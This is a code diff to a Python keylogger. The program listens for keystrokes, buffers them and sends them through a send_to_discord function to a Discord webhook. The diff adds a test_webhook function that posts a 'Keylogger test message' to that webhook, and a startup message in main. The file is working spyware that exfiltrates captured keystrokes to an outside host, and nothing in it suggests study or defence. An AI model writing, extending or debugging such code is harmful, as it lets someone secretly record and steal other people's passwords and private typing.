@@ -31,6 +31,15 @@ def send_to_discord(keys):
     except Exception as e:
         return False
 
+def test_webhook():
+    """Test if webhook is working."""
+    try:
+        response = requests.post(WEBHOOK_URL, json={"content": "Keylogger test message"}, timeout=5)
+        response.raise_for_status()
+        print("Webhook test: OK")
+    except Exception as e:
+        print(f"Webhook test failed: {e}")
+
 def on_press(key):
     global key_buffer, last_flush
     
@@ -56,6 +65,8 @@ def on_release(key):
         return False
 
 def main():
+    test_webhook()
+    print("Keylogger running. Press ESC to stop.")
     with Listener(on_press=on_press, on_release=on_release) as listener:
         listener.join()
 
